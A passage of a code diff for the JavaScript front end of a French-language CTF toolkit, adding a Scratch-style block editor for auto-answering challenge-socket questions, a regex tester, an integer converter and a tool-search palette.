+    return `${BLK_PY_FX.has(name) ? "fx." : ""}${name}(${s.join(", ")})`;
+  }
+  return "None";
+}
+// Enlève les parenthèses qui entourent toute l'expression (plus lisible).
+function blkStripOuter(s) {
+  if (!s.startsWith("(") || !s.endsWith(")")) return s;
+  let d = 0;
+  for (let k = 0; k < s.length; k++) { if (s[k] === "(") d++; else if (s[k] === ")") { d--; if (d === 0 && k < s.length - 1) return s; } }
+  return s.slice(1, -1);
+}
+function blkGenScript(r) {
+  const names = [...new Set(r.vars.map(v => v.name).filter(n => /^[A-Za-z_]\w*$/.test(n || "")))];
+  const lines = ["def reponse(q, v):"];
+  names.forEach(n => lines.push(`    ${n} = num(v[${JSON.stringify(n)}])`));
+  lines.push(`    return ${r.blockTree ? blkStripOuter(blkToPy(r.blockTree)) : "None"}`);
+  return lines.join("\n") + "\n";
+}
+// Un script « suivable » : def reponse(q, v): + lignes x = num(v["x"]) + return <expr>.
+function blkParseScript(code) {
+  const lines = String(code || "").split("\n").map(l => l.replace(/\s+$/, "")).filter(l => l.trim() && !/^\s*#/.test(l));
+  if (!lines.length || !/^def\s+(reponse|solve|answer)\s*\(\s*q\s*,\s*v\s*\)\s*:$/.test(lines[0].trim())) return { ok: false };
+  const body = lines.slice(1);
+  if (!body.length) return { ok: false };
+  for (const l of body.slice(0, -1)) {
+    if (!/^\s+[A-Za-z_]\w*\s*=\s*(num\()?\s*v\[\s*("[^"]*"|'[^']*')\s*\]\s*\)?\s*$/.test(l)) return { ok: false };
+  }
+  const m = body[body.length - 1].match(/^\s+return\s+(.*?)\s*(#.*)?$/);
+  if (!m) return { ok: false };
+  return blkParse(m[1], "python");
+}
+// Le script est-il le nôtre (généré ou réécrit dans la forme suivable) ?
+function blkScriptIsCustom(r) {
+  const s = (r.script || "").trim();
+  if (!s || s === PWN_SCRIPT_TEMPLATE.trim()) return false;
+  return !blkParseScript(r.script).ok;
+}
+// Après un changement des blocs (ou des variables) : formule + script suivent.
+function blkSyncFromTree(r) {
+  const comp = compileBlock(r.blockTree);
+  if (comp.ok) r.formula = comp.s;
+  if (!r.scriptCustom) r.script = blkGenScript(r);
+}
+// Mise à niveau d'une règle enregistrée avant la synchro.
+function blkInitSync(r) {
+  if (r._synced) return;
+  r._synced = true;
+  if (!r.blockTree && (r.formula || "").trim()) { const p = blkParse(r.formula, "formula"); if (p.ok) r.blockTree = p.node; }
+  r.scriptCustom = blkScriptIsCustom(r);
+  if (!r.scriptCustom) r.script = blkGenScript(r);
+}
+
+// Un chemin = [racine, segments...] ; racine "M" = la réponse, "L3" = le 4e bloc
+// posé librement sur le plan. Segments : "a"/"b" pour un opérateur, index pour une fonction.
+// r.blockLoose = [{ n: nœud, x, y }] (positions en px dans le plan de travail).
+function blkLooseNorm(r) {
+  // ancien format (nœuds nus, sans position) : on les aligne en haut du plan
+  r.blockLoose = (r.blockLoose || []).filter(Boolean).map((e, i) => e.n !== undefined ? e : { n: e, x: 16 + (i % 4) * 150, y: 80 + Math.floor(i / 4) * 54 }).filter(e => e.n);
+  if (!r.answerPos) r.answerPos = { x: 16, y: 16 };
+}
+function blkRoot(r, key) { if (key === "M") return r.blockTree; const e = (r.blockLoose || [])[+String(key).slice(1)]; return e ? e.n : null; }
+function blkNodeAt(r, path) {
+  let n = blkRoot(r, path[0]);
+  for (const seg of path.slice(1)) { if (!n) return null; n = n.t === "op" ? (seg === "a" ? n.a : n.b) : n.t === "fn" ? n.args[+seg] : null; }
+  return n;
+}
+function blkSetAt(r, path, val) {
+  if (path.length === 1) {
+    if (path[0] === "M") r.blockTree = val;
+    else { const e = (r.blockLoose || [])[+String(path[0]).slice(1)]; if (e) e.n = val; }
+    return;
+  }
+  const parent = blkNodeAt(r, path.slice(0, -1)), seg = path[path.length - 1];
+  if (!parent) return;
+  if (parent.t === "op") { if (seg === "a") parent.a = val; else parent.b = val; }
+  else if (parent.t === "fn") parent.args[+seg] = val;
+}
+// Fabrique un bloc vide à partir d'un choix de la palette.
+function blkMake(kind) {
+  if (kind.startsWith("var:")) return { t: "var", name: kind.slice(4) };
+  if (kind === "num") return { t: "num", val: "" };
+  if (kind === "str") return { t: "str", val: "" };
+  if (kind.startsWith("op:")) return { t: "op", op: kind.slice(3), a: null, b: null };
+  if (kind === "fnfree") return { t: "fn", fn: "", free: true, args: [null] };
+  if (kind.startsWith("fn:") || kind.startsWith("fn1:")) {
+    const f = kind.slice(kind.indexOf(":") + 1); const d = BLK_FUNC_BY[f];
+    return { t: "fn", fn: f, args: (d ? d[1] : [""]).map(() => null) };
+  }
+  return null;
+}
+function blkLabel(fn) { const d = BLK_FUNC_BY[fn]; return d ? d[2] : fn; }
+
+// Rendu d'un nœud (ou d'un trou vide) en HTML, avec son chemin encodé.
+function renderBlockNode(node, path, slotLabel = "") {
+  const p = JSON.stringify(path).replace(/"/g, "&quot;");
+  if (!node) {
+    const opt = slotLabel.endsWith("?");
+    // Trou façon Scratch : on y tape directement un nombre, un texte ou un nom
+    // de variable, on y glisse un bloc, ou « + » ouvre la palette.
+    const ph = slotLabel ? slotLabel.replace(/\?$/, "") : "";
+    return `<span class="blk-slot${opt ? " opt" : ""}" data-path="${p}" title="${opt ? "facultatif : " : ""}tape une valeur, glisse un bloc ici, ou clique +"><input class="blk-slot-in" data-path="${p}" placeholder="${escapeHtml(ph)}" size="${Math.max(2, ph.length)}" spellcheck="false" autocomplete="off" aria-label="${escapeHtml(ph || "valeur")}"><button type="button" class="blk-slot-pick" data-path="${p}" title="choisir un bloc" aria-label="choisir un bloc">+</button></span>`;
+  }
+  const del = `<button type="button" class="blk-del" data-path="${p}" title="enlever ce bloc" aria-label="enlever">×</button>`;
+  const drag = `draggable="true" data-bpath="${p}"`;
+  if (node.t === "var") return `<span class="blk blk-var" ${drag}>${escapeHtml(node.name || "?")}${del}</span>`;
+  if (node.t === "num") return `<span class="blk blk-num" ${drag}><input class="blk-in" data-path="${p}" inputmode="numeric" value="${escapeHtml(String(node.val ?? ""))}" placeholder="0">${del}</span>`;
+  if (node.t === "str") return `<span class="blk blk-str" ${drag}>“<input class="blk-in" data-path="${p}" value="${escapeHtml(String(node.val ?? ""))}" placeholder="texte">”${del}</span>`;
+  if (node.t === "op") {
+    const sel = `<select class="blk-op-sel" data-path="${p}" title="changer l'opérateur">${BLK_OPS.map(([v, l]) => `<option value="${escapeHtml(v)}"${v === node.op ? " selected" : ""} title="${escapeHtml(l)}">${escapeHtml(v)}</option>`).join("")}</select>`;
+    return `<span class="blk blk-op" ${drag}>${renderBlockNode(node.a, path.concat("a"))}${sel}${renderBlockNode(node.b, path.concat("b"))}${del}</span>`;
+  }
+  if (node.t === "fn") {
+    const def = BLK_FUNC_BY[node.fn];
+    const labels = def ? def[1] : [];
+    const many = (node.args || []).length > 1;
+    const inner = (node.args || []).map((c, i) => renderBlockNode(c, path.concat(String(i)), many || node.free ? (labels[i] || `arg ${i + 1}`) : "")).join('<span class="blk-comma">,</span>');
+    if (node.fn === "__if" || node.fn === "__idx") {
+      const [c0, c1, c2] = (node.args || []).map((c, i) => renderBlockNode(c, path.concat(String(i)), labels[i]));
+      const body = node.fn === "__if"
+        ? `<span class="blk-fn-name">si</span>${c0}<span class="blk-fn-name">alors</span>${c1}<span class="blk-fn-name">sinon</span>${c2}`
+        : `<span class="blk-fn-name">élément</span>${c1}<span class="blk-fn-name">de</span>${c0}`;
+      return `<span class="blk blk-fn" ${drag}>${body}${del}</span>`;
+    }
+    const name = node.free
+      ? `<input class="blk-in blk-fname" data-path="${p}" value="${escapeHtml(node.fn || "")}" placeholder="fonction" spellcheck="false" title="nom d'une fonction du moteur (voir « Toutes les fonctions »)">`
+      : `<span class="blk-fn-name" title="${escapeHtml(node.fn)}()">${escapeHtml(blkLabel(node.fn))}</span>`;
+    const arity = node.free ? `<span class="blk-arity"><button type="button" class="blk-argm" data-path="${p}" title="un trou de moins">−</button><button type="button" class="blk-argp" data-path="${p}" title="un trou de plus">+</button></span>` : "";
+    return `<span class="blk blk-fn" ${drag}>${name}<span class="blk-paren">(</span>${inner}<span class="blk-paren">)</span>${arity}${del}</span>`;
+  }
+  return "";
+}
+
+// Palette permanente façon Scratch : onglets de catégories + recherche.
+function blkPaletteItems(r) {
+  const names = r.vars.map(v => v.name).filter(Boolean);
+  const items = names.map(n => ({ kind: "var:" + n, label: n, cls: "blk-var", cat: "base", find: n }));
+  items.push({ kind: "num", label: "nombre", cls: "blk-num", cat: "base", find: "nombre number" },
+             { kind: "str", label: "texte", cls: "blk-str", cat: "base", find: "texte string" },
+             { kind: "fnfree", label: "fonction libre…", cls: "blk-fn", cat: "base", find: "fonction libre autre" });
+  BLK_OPS.forEach(([v, l, cat]) => items.push({ kind: "op:" + v, label: `a ${v} b`, cls: "blk-op", cat, find: `${v} ${l}`, title: l }));
+  BLK_FUNCS.forEach(([f, args, l, cat]) => items.push({ kind: "fn:" + f, label: l, cls: "blk-fn", cat, find: `${f} ${l}`, title: f.startsWith("__") ? l : `${f}(${args.join(", ")})` }));
+  return items;
+}
+function blkPaletteHTML(r, chipTag = "span") {
+  const cur = r.blkCat || "base";
+  const tabs = BLK_CATS.map(([k, l]) => `<button type="button" class="blk-cat${k === cur ? " on" : ""}" data-cat="${k}">${escapeHtml(l)}</button>`).join("");
+  const chips = blkPaletteItems(r).map(it =>
+    `<${chipTag} ${chipTag === "button" ? 'type="button" ' : ""}class="blk-pal-chip ${it.cls}" draggable="true" data-kind="${escapeHtml(it.kind)}" data-cat="${it.cat}" data-find="${escapeHtml(it.find.toLowerCase())}" title="${escapeHtml(it.title || "glisse-le dans un trou ou sur l'établi")}"${it.cat === cur ? "" : " hidden"}>${escapeHtml(it.label)}</${chipTag}>`).join("");
+  const noVar = !r.vars.some(v => v.name) ? `<span class="blk-pal-empty" data-cat="base"${cur === "base" ? "" : " hidden"}>${escapeHtml(r._noVarHint || "pas encore de variable : sélectionne un nombre dans le terminal")}</span>` : "";
+  return `<div class="blk-pal-top"><div class="blk-cats" role="tablist">${tabs}</div><input type="search" class="blk-search" placeholder="chercher un bloc…" spellcheck="false" aria-label="chercher un bloc"></div>
+    <div class="blk-pal-chips">${noVar}${chips}<span class="blk-pal-none" hidden>aucun bloc ne correspond</span></div>`;
+}
+// Filtre des puces sans re-rendu (garde le focus dans la recherche).
+function blkWirePalette(pal, r) {
+  const apply = () => {
+    const q = pal.querySelector(".blk-search").value.trim().toLowerCase();
+    const cur = r.blkCat || "base";
+    let shown = 0;
+    pal.querySelectorAll(".blk-pal-chip, .blk-pal-empty").forEach(c => {
+      const vis = q ? (c.dataset.find || "").includes(q) : c.dataset.cat === cur;
+      c.hidden = !vis; if (vis && c.classList.contains("blk-pal-chip")) shown++;
+    });
+    pal.querySelector(".blk-pal-none").hidden = shown > 0 || !q;
+    pal.querySelectorAll(".blk-cat").forEach(b => b.classList.toggle("on", !q && b.dataset.cat === cur));
+  };
+  pal.querySelectorAll(".blk-cat").forEach(b => b.addEventListener("click", () => { r.blkCat = b.dataset.cat; pal.querySelector(".blk-search").value = ""; apply(); }));
+  pal.querySelector(".blk-search").addEventListener("input", apply);
+  pal.querySelector(".blk-search").addEventListener("keydown", (e) => { if (e.key === "Escape") { e.target.value = ""; apply(); } });
+  return apply;
+}
+
+// Remplit l'éditeur de blocs d'une règle et branche ses interactions.
+// Plan de travail libre façon Scratch : la réponse et les autres blocs sont
+// posés où on les lâche (x/y), on les assemble ensuite en les glissant dans les trous.
+let blkDragOff = { dx: 12, dy: 12 };   // où on a attrapé le bloc (pour le reposer au même endroit)
+function renderBlockEditor(card, r) {
+  const host = card.querySelector(".pr-blocks-editor");
+  if (!host) return;
+  blkLooseNorm(r);
+  blkSyncFromTree(r);
+  const comp = compileBlock(r.blockTree);
+  const search = host.querySelector(".blk-search")?.value || "";
+  const at = (o) => `left:${Math.round(o.x)}px;top:${Math.round(o.y)}px`;
+  host.innerHTML = `
+    <div class="blk-palette">${blkPaletteHTML(r)}</div>
+    <div class="blk-canvas">
+      <div class="blk-root blk-answer" draggable="true" style="${at(r.answerPos)}" title="attrape « réponse = » pour déplacer"><span class="blk-answer-t">réponse =</span>${renderBlockNode(r.blockTree, ["M"])}</div>
+      ${r.blockLoose.map((e, i) => `<div class="blk-root blk-loose" style="${at(e)}">${renderBlockNode(e.n, ["L" + i])}</div>`).join("")}
+      ${r.blockLoose.length ? "" : `<span class="blk-bench-hint">Plan libre : lâche les blocs où tu veux, côte à côte, puis glisse-les dans les trous. Dans un trou, tu peux aussi taper un nombre ou un texte.</span>`}
+    </div>
+    <div class="blk-foot">
+      <span class="blk-eq">réponse envoyée =</span>
+      <code class="blk-formula${comp.ok ? "" : " bad"}">${comp.ok ? escapeHtml(comp.s) : "bloc incomplet…"}</code>
+      ${r.blockLoose.length ? `<button type="button" class="btn-link blk-clear-bench" title="supprime les blocs posés à côté (pas la réponse)">ranger les blocs en trop</button>` : ""}
+    </div>`;
+  const pal = host.querySelector(".blk-palette");
+  const applyFilter = blkWirePalette(pal, r);
+  if (search) { pal.querySelector(".blk-search").value = search; applyFilter(); }
+  // r._onChange : éditeur réutilisé ailleurs (Prog > Page web) ; sinon règle socket
+  const changed = () => { if (r._onChange) r._onChange(); else { pwnSave(); schedulePwnPreview(); } };
+  const refresh = () => { renderBlockEditor(card, r); changed(); };
+  const pathOf = (el) => JSON.parse(el.dataset.path);
+  const canvas = host.querySelector(".blk-canvas");
+  // hauteur du plan : suit les blocs posés le plus bas
+  let bottom = 0;
+  canvas.querySelectorAll(".blk-root").forEach(el => { bottom = Math.max(bottom, el.offsetTop + el.offsetHeight); });
+  canvas.style.height = Math.max(200, bottom + 70) + "px";
+
+  host.querySelectorAll(".blk-slot-pick").forEach(b => b.addEventListener("click", (e) => { e.stopPropagation(); openBlockPalette(e.currentTarget, r, pathOf(e.currentTarget), refresh); }));
+  host.querySelectorAll(".blk-slot").forEach(s => s.addEventListener("click", (e) => { if (e.target === s) s.querySelector(".blk-slot-in")?.focus(); }));
+  // taper dans un trou : nombre -> bloc nombre, nom de variable -> variable, sinon texte
+  host.querySelectorAll(".blk-slot-in").forEach(inp => {
+    const commit = () => {
+      const v = inp.value.trim(); if (!v) return;
+      const names = r.vars.map(x => x.name).filter(Boolean);
+      const node = names.includes(v) ? { t: "var", name: v }
+        : (!isNaN(Number(v)) ? { t: "num", val: v } : { t: "str", val: inp.value });
+      blkSetAt(r, pathOf(inp), node); refresh();
+    };
+    inp.addEventListener("keydown", (e) => { if (e.key === "Enter") { e.preventDefault(); commit(); } else if (e.key === "Escape") { inp.value = ""; inp.blur(); } });
+    inp.addEventListener("change", commit);
+  });
+  host.querySelectorAll(".blk-del").forEach(b => b.addEventListener("click", (e) => { e.stopPropagation(); blkSetAt(r, pathOf(e.currentTarget), null); refresh(); }));
+  host.querySelectorAll(".blk-op-sel").forEach(s => s.addEventListener("change", (e) => { const n = blkNodeAt(r, pathOf(e.currentTarget)); if (n) n.op = e.currentTarget.value; refresh(); }));
+  host.querySelectorAll(".blk-argp, .blk-argm").forEach(b => b.addEventListener("click", (e) => {
+    const n = blkNodeAt(r, pathOf(e.currentTarget)); if (!n) return;
+    if (e.currentTarget.classList.contains("blk-argp")) n.args.push(null); else if (n.args.length) n.args.pop();
+    refresh();
+  }));
+  host.querySelector(".blk-clear-bench")?.addEventListener("click", () => { r.blockLoose = []; refresh(); });
+  host.querySelectorAll(".blk-in").forEach(inp => inp.addEventListener("input", (e) => {
+    const n = blkNodeAt(r, pathOf(e.currentTarget)); if (!n) return;
+    if (e.currentTarget.classList.contains("blk-fname")) n.fn = e.currentTarget.value.trim(); else n.val = e.currentTarget.value;
+    blkSyncFromTree(r); const comp2 = compileBlock(r.blockTree);
+    const code = host.querySelector(".blk-formula"); if (code) { code.textContent = comp2.ok ? comp2.s : "bloc incomplet…"; code.classList.toggle("bad", !comp2.ok); }
+    changed();
+  }));
+  // ── glisser-déposer façon Scratch ──
+  const grab = (e, el) => { const rc = el.getBoundingClientRect(); blkDragOff = { dx: e.clientX - rc.left, dy: e.clientY - rc.top }; };
+  host.querySelectorAll(".blk-pal-chip").forEach(c => c.addEventListener("dragstart", (e) => {
+    grab(e, c); e.dataTransfer.setData("text/plain", "new:" + c.dataset.kind); e.dataTransfer.effectAllowed = "copyMove";
+  }));
+  host.querySelectorAll(".blk[data-bpath]").forEach(b => b.addEventListener("dragstart", (e) => {
+    if (e.target.closest("input, select, .blk-del, .blk-slot")) { e.preventDefault(); return; }
+    e.stopPropagation(); grab(e, b);
+    e.dataTransfer.setData("text/plain", "move:" + b.dataset.bpath); e.dataTransfer.effectAllowed = "copyMove";
+  }));
+  const ans = host.querySelector(".blk-answer");
+  ans.addEventListener("dragstart", (e) => {
+    if (e.target !== ans && e.target.closest?.(".blk, .blk-slot, input, select, button")) return;  // un bloc intérieur gère son propre glisser
+    grab(e, ans); e.dataTransfer.setData("text/plain", "answer"); e.dataTransfer.effectAllowed = "move";
+  });
+  // Lit ce qui est glissé : un nouveau bloc, ou un bloc retiré de sa place.
+  const take = (data, target) => {
+    if (data.startsWith("new:")) return blkMake(data.slice(4));
+    if (!data.startsWith("move:")) return null;
+    const src = JSON.parse(data.slice(5));
+    if (target && src.length <= target.length && src.every((s, i) => String(target[i]) === String(s))) return null;  // pas dans lui-même
+    const node = blkNodeAt(r, src); if (!node) return null;
+    blkSetAt(r, src, null);
+    return node;
+  };
+  host.querySelectorAll(".blk-slot").forEach(t => {
+    t.addEventListener("dragover", (e) => { e.preventDefault(); e.stopPropagation(); t.classList.add("drop-over"); });
+    t.addEventListener("dragleave", (e) => { if (!t.contains(e.relatedTarget)) t.classList.remove("drop-over"); });
+    t.addEventListener("drop", (e) => {
+      e.preventDefault(); e.stopPropagation(); t.classList.remove("drop-over");
+      const target = pathOf(t);
+      const node = take(e.dataTransfer.getData("text/plain") || "", target); if (!node) return;
+      blkSetAt(r, target, node); refresh();
+    });
+  });
+  // Ailleurs sur le plan : le bloc reste exactement là où on le lâche.
+  canvas.addEventListener("dragover", (e) => { e.preventDefault(); canvas.classList.add("drop-over"); });
+  canvas.addEventListener("dragleave", (e) => { if (!canvas.contains(e.relatedTarget)) canvas.classList.remove("drop-over"); });
+  canvas.addEventListener("drop", (e) => {
+    e.preventDefault(); canvas.classList.remove("drop-over");
+    const data = e.dataTransfer.getData("text/plain") || "";
+    const rc = canvas.getBoundingClientRect();
+    const pos = {
+      x: Math.max(0, Math.min(canvas.clientWidth - 48, e.clientX - rc.left + canvas.scrollLeft - blkDragOff.dx)),
+      y: Math.max(0, e.clientY - rc.top + canvas.scrollTop - blkDragOff.dy),
+    };
+    if (data === "answer") { r.answerPos = pos; refresh(); return; }
+    const m = data.match(/^move:\[\s*"L(\d+)"\s*\]$/);
+    if (m) { const ent = r.blockLoose[+m[1]]; if (ent) { ent.x = pos.x; ent.y = pos.y; } refresh(); return; }
+    // réponse vide : un dépôt sur sa ligne la remplit directement
+    const onAnswer = !!e.target.closest(".blk-answer") && !r.blockTree;
+    const node = take(data, null); if (!node) return;
+    if (onAnswer) r.blockTree = node; else r.blockLoose.push({ n: node, x: pos.x, y: pos.y });
+    refresh();
+  });
+}
+
+// Palette flottante (clic sur un trou) : mêmes blocs, avec recherche.
+let blkPopEl = null;
+function closeBlockPalette() { if (blkPopEl) { blkPopEl.remove(); blkPopEl = null; document.removeEventListener("pointerdown", blkPopOutside, true); } }
+function blkPopOutside(e) { if (blkPopEl && !blkPopEl.contains(e.target) && !e.target.closest(".blk-slot-pick")) closeBlockPalette(); }
+function openBlockPalette(anchor, r, path, done) {
+  closeBlockPalette();
+  const pop = document.createElement("div");
+  pop.className = "blk-pop blk-palette";
+  pop.innerHTML = blkPaletteHTML(r, "button");
+  document.body.appendChild(pop);
+  blkPopEl = pop;
+  blkWirePalette(pop, r);
+  const rc = anchor.getBoundingClientRect();
+  pop.style.left = Math.max(8, Math.min(rc.left, window.innerWidth - pop.offsetWidth - 12)) + "px";
+  pop.style.top = (rc.bottom + pop.offsetHeight + 12 > window.innerHeight ? Math.max(8, rc.top - pop.offsetHeight - 6) : rc.bottom + 6) + "px";
+  pop.querySelectorAll(".blk-pal-chip").forEach(b => { b.draggable = false; b.addEventListener("click", () => { blkSetAt(r, path, blkMake(b.dataset.kind)); closeBlockPalette(); done(); }); });
+  pop.querySelector(".blk-search").focus();
+  setTimeout(() => document.addEventListener("pointerdown", blkPopOutside, true), 0);
 }
 
 // ── puces de fonctions (dans la règle active, mode formule) ──
@@ -2806,7 +4096,7 @@ pwnChipsEl.addEventListener("click", (e) => {
 function placePwnChips() {
   const slot = $(`.pwn-rule[data-i="${pwn.active}"] .pr-chips-slot`);
   const r = pwn.rules[pwn.active];
-  if (slot && r && r.mode !== "script") slot.appendChild(pwnChipsEl);
+  if (slot && r && r.mode !== "script" && r.useBlocks === false) slot.appendChild(pwnChipsEl);
   else pwnChipsEl.remove();
 }
 
@@ -2874,24 +4164,68 @@ $("#btn-pwn-add-rule").addEventListener("click", () => {
 PWN_OPT_IDS.forEach(id => $("#" + id).addEventListener("input", pwnSave));
 
 // ── réponse automatique ──
-$("#btn-pwn-auto").addEventListener("click", () => {
+$("#btn-pwn-auto").addEventListener("click", async () => {
   if (pwn.auto) { pwnSendWs({ action: "auto_stop" }); return; }
   const rules = pwnRulesPayload();
   if (!rules.some(r => r.mode === "script" ? (r.script || "").trim() : (r.formula || "").trim())) {
     showToast("Il faut au moins une règle avec une formule ou un script.", 5000, "fail"); return;
   }
+  // Toujours une connexion neuve : le service attend souvent qu'on réponde dès
+  // la première question, et une ancienne session est déjà « grillée ».
+  const btn = $("#btn-pwn-auto");
+  setBtnPhase(btn, "busy");
+  if (state.pwnWs) { try { state.pwnWs.close(); } catch { /* déjà fermé */ } }
+  state.pwnWs = null; state.pwnConnected = false;
+  pwnLog("status-line", "── réponse automatique : nouvelle connexion ──");
+  $("#btn-pwn-connect").click();
+  const ok = await waitPwnConnected();
+  if (!ok) { setBtnPhase(btn, "fail"); showToast("Connexion impossible avant la réponse automatique.", 5000, "fail"); return; }
   pwnSendWs({
     action: "auto_start", rules,
     stop: $("#pwn-stop").value, max: parseInt($("#pwn-max").value, 10) || 1000,
     initial: $("#pwn-initial").value, debounce: (parseInt($("#pwn-debounce").value, 10) || 0) / 1000,
   });
 });
+// Tester les regex : relance une connexion fraîche, récupère ce que le serveur
+// envoie, et surligne dans le terminal ce que capture chaque variable.
+// Le bouton est dans chaque règle (à côté de ses variables).
+async function pwnRegTest(btn, ruleIndex) {
+  if (pwn.auto) { showToast("Arrête d'abord la réponse automatique.", 4000, "fail"); return; }
+  const rule = pwn.rules[ruleIndex] || activeRule();
+  if (!rule.vars.some(v => v.name && v.regex)) { showToast("Cette règle n'a pas de variable avec une regex : sélectionne un nombre dans le terminal.", 4500, "fail"); return; }
+  setBtnPhase(btn, "busy");
+  // connexion fraîche (le service se ferme souvent après chaque essai)
+  if (state.pwnWs) { try { state.pwnWs.close(); } catch { /* déjà fermé */ } }
+  state.pwnWs = null; state.pwnConnected = false;
+  $("#btn-pwn-connect").click();
+  const ok = await waitPwnConnected();
+  if (!ok) { setBtnPhase(btn, "fail"); showToast("Connexion impossible pour le test.", 5000, "fail"); return; }
+  // laisse le serveur parler
+  pwn.sinceSend = "";
+  const t0 = Date.now();
+  while (Date.now() - t0 < 1600 && !pwn.sinceSend.trim()) await new Promise(r => setTimeout(r, 100));
+  const text = pwn.sinceSend || pwn.lastBlock || state.pwnLastRecv || "";
+  const { html, count } = highlightVars(text, rule.vars);
+  const term = $("#pwn-terminal");
+  const box = document.createElement("div");
+  box.className = "rx-result";
+  box.innerHTML = `<div class="rx-result-head">${ic("crosshair")}Test des regex — règle ${pwn.rules.indexOf(rule) + 1} : ${count} correspondance(s)</div>`
+    + `<div class="rx-result-body">${html || '<span class="muted">(rien reçu du serveur)</span>'}</div>`;
+  term.appendChild(box);
+  term.scrollTop = term.scrollHeight;
+  // le résultat s'affiche dans le terminal : on le ramène à l'écran s'il est hors champ
+  const tr = term.getBoundingClientRect();
+  if (tr.bottom < 0 || tr.top > window.innerHeight) term.scrollIntoView({ behavior: "smooth", block: "center" });
+  setBtnPhase(btn, count ? "ok" : "fail");
+  showToast(count ? `${count} correspondance(s) surlignée(s) dans le terminal.` : "Aucune de tes regex ne correspond à ce qui est reçu.", 4000, count ? "ok" : "fail");
+}
 function onPwnAuto(msg) {
   const st = $("#pwn-auto-status");
   const btn = $("#btn-pwn-auto");
   if (msg.state === "running") {
     pwn.auto = true;
-    btn.textContent = "■ Arrêter la réponse automatique";
+    setBtnPhase(btn, null);
+    btn.innerHTML = ic("square") + "Arrêter la réponse automatique";
     btn.classList.add("running");
     st.className = "pwn-auto-status running";
     st.innerHTML = `<b>En cours…</b> ${msg.rules} règle(s), en attente de la première question`;
@@ -2900,18 +4234,19 @@ function onPwnAuto(msg) {
     st.innerHTML = `<b>Tour ${msg.iter}</b> · règle ${pwnRuleNumber(msg.rule)} · ${vals || "(script)"} → <code>${escapeHtml(String(msg.result).slice(0, 60))}</code>`;
   } else if (msg.state === "stopped") {
     pwn.auto = false;
-    btn.textContent = "▶ Répondre automatiquement";
+    setBtnPhase(btn, null);
+    btn.innerHTML = ic("play") + "Relancer la réponse automatique";
     btn.classList.remove("running");
     schedulePwnPreview();
     const found = msg.reason === "flag trouvé" && msg.match;
     st.className = "pwn-auto-status " + (found ? "found" : "stopped");
     st.innerHTML = found
-      ? `<b>🏁 Flag trouvé après ${msg.iter} tour(s)</b><div class="pwn-flag">${escapeHtml(msg.match)}</div>
+      ? `<b>${ic("flag", "ic-flag")}Flag trouvé après ${msg.iter} tour(s)</b><div class="pwn-flag">${escapeHtml(msg.match)}</div>
          <button type="button" id="btn-pwn-save-flag">Enregistrer comme flag du challenge</button>`
       : `<b>Arrêté</b> après ${msg.iter ?? 0} tour(s) : ${escapeHtml(msg.reason || "")}` +
         (msg.tail ? `<div class="muted" style="margin-top:6px">Dernier texte reçu :</div><pre class="output">${escapeHtml(msg.tail)}</pre>` : "");
     if (found) {
-      showToast(`🏁 Flag : <b>${escapeHtml(msg.match)}</b>`, 8000, "ok");
+      showToast(`${ic("flag")}Flag : <b>${escapeHtml(msg.match)}</b>`, 8000, "ok");
       $("#btn-pwn-save-flag").addEventListener("click", async () => {
         if (!requireChallenge()) return;
         await API.post(`/api/ctfs/${enc(state.ctf)}/${enc(state.cat)}/${enc(state.chall)}/flag`, { flag: msg.match });
@@ -3052,6 +4387,10 @@ $("#btn-cyclic-find").addEventListener("click", async () => {
       : `Pas trouvé (valeur interprétée : "${r.interpreted_as}") — vérifie qu'elle vient bien du motif généré ci-dessus.`;
   } catch (e) { $("#cyclic-find-output").textContent = "Erreur: " + e.message; }
 });
+$("#btn-int-convert").addEventListener("click", async () => {
+  try { $("#int-output").textContent = formatResult(await API.post("/api/rev/int-convert", { value: $("#int-input").value })); }
+  catch (e) { $("#int-output").textContent = "Erreur: " + e.message; }
+});
 
 // ── OSINT ────────────────────────────────────────────────────────────
 $$("[data-osint]").forEach(btn => btn.addEventListener("click", async () => {
@@ -3098,18 +4437,858 @@ $("#btn-grep-flags").addEventListener("click", async () => {
 
 // ── Init ─────────────────────────────────────────────────────────────
 (async function init() {
+  // Accueil au lancement, mais jamais bloquant : « Entrer sans challenge »
+  // (ou Échap) ouvre toutes les catégories sans challenge. On en enregistre
+  // un quand on veut (« Enregistrer le challenge » dans un onglet).
   startOnboarding();
   renderActiveBadge();
   await loadToolsStatus();
   await loadWordlists();
   await refreshCaidoStatus();
-  // recharge le dernier challenge actif (ex: après avoir relancé ctfweb),
-  // sans sortir de l'écran de démarrage -- c'est la tuile "Continuer" qui
-  // fait entrer
-  try {
-    const cur = await API.get("/api/ctfs/current");
-    if (cur && cur.ctf && cur.cat && cur.chall) {
-      await setActiveChallenge(cur.ctf, cur.cat, cur.chall);
-    }
-  } catch (e) { /* pas de challenge actif, pas grave */ }
 })();
+
+// ════════════════════════════════════════════════════════════════════
+// Palette de recherche d'outils (Ctrl+K / « / »). Indexe chaque outil de
+// chaque onglet par son titre, sa description, sa carte et son onglet,
+// puis y saute (bon onglet, bon panneau web, défilement + surlignage).
+// Rend l'appli utilisable même avec une grande quantité d'outils : on
+// tape ce qu'on veut faire, on n'a pas à savoir où c'est rangé.
+// ════════════════════════════════════════════════════════════════════
+(function toolPalette() {
+  const TAB_LABEL = { dashboard: "Accueil", stego: "Stégano", forensics: "Forensics", crypto: "Crypto", web: "Web", pwn: "Pwn / Prog", rev: "Reverse", osint: "OSINT" };
+  const overlay = $("#tool-palette"), input = $("#tp-input"), list = $("#tp-results");
+  if (!overlay || !input) return;
+  let index = [], results = [], sel = 0;
+
+  function buildIndex() {
+    const out = [];
+    $$(".view").forEach(view => {
+      const vid = view.id.replace("view-", "");
+      if (!(vid in TAB_LABEL)) return;
+      view.querySelectorAll("button.tile, .web-tool-btn").forEach(el => {
+        const titleEl = el.querySelector(".tile-title, .wt-label b");
+        if (!titleEl) return;
+        const title = titleEl.textContent.trim();
+        if (!title) return;
+        const subEl = el.querySelector(".tile-sub, .wt-desc");
+        const sub = subEl ? subEl.textContent.trim() : "";
+        const card = el.closest(".card");
+        const ctx = card && card.querySelector("h2") ? card.querySelector("h2").textContent.trim() : "";
+        out.push({ el, vid, title, sub, ctx, hay: (title + " " + sub + " " + ctx + " " + TAB_LABEL[vid]).toLowerCase() });
+      });
+    });
+    return out;
+  }
+
+  function search(q) {
+    q = q.trim().toLowerCase();
+    if (!q) return index.slice(0, 50);
+    const toks = q.split(/\s+/).filter(Boolean);
+    return index.filter(e => toks.every(t => e.hay.includes(t)))
+      .map(e => {
+        const tl = e.title.toLowerCase();
+        let s = 0;
